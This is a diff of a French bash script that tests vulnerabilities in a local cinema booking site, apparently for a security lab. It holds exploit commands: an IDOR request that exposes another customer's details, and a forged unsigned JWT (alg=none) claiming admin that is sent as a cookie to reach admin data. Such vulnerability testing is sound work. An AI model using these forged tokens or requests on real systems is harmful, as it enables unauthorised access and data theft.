@@ -1,6 +1,7 @@
 #!/bin/bash
 # Tests des failles 1 a 3 du site CinePhoria. A lancer sur debian37 : bash test_failles.sh
 B=http://localhost/cinema
+FORGE="eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyX2lkIjoxLCJ1c2VybmFtZSI6ImFkbWluIn0"
 
 echo "=== 0. Site en ligne ==="
 curl -s -o /dev/null -w "HTTP %{http_code}\n" $B/
@@ -21,8 +22,8 @@ curl -s -b /tmp/ck.txt "$B/reservation.php?id=2" | grep -iE "Client|@"
 echo "(nom + email d'un AUTRE client affiches alors qu'on est alice)"
 
 echo
-echo "=== Faille 1c : JWT alg=none - token forge, acces admin (user_id=1) ==="
-curl -s -H "Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyX2lkIjoxLCJ1c2VybmFtZSI6ImFkbWluIn0" $B/api.php
+echo "=== Faille 1c : JWT alg=none - token forge en cookie, acces admin (user_id=1) ==="
+curl -s -b "token=$FORGE" $B/api.php
 echo
 echo "(reservations de l'admin renvoyees avec un token NON signe)"
 
